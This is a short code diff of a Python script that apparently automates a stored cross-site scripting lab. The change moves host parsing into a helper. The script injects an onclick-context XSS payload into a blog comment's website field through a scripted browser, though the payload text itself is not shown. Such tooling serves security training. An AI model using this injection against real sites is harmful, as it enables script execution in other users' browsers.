@@ -1,7 +1,6 @@
 #!/usr/bin/env python3
-from urllib.parse import urlparse
-
 from lib.browser import launch
+from lib.client import origin
 from lib.xss import contexts, driver
 
 VIEW = "/post?postId=1"
@@ -13,9 +12,8 @@ _ONCLICK = (
 
 
 def solve(args) -> driver.Hit | None:
-    host = urlparse(args.url if "//" in args.url else f"//{args.url}").netloc
     payload = contexts.ONCLICK.payloads(args.js)[0]
-    with launch(host, session=args.session, headless=not args.headful) as browser:
+    with launch(origin(args.url), session=args.session, headless=not args.headful) as browser:
         p = browser.page
         p.goto(VIEW, wait_until="load")
         p.fill("[name=website]", payload)
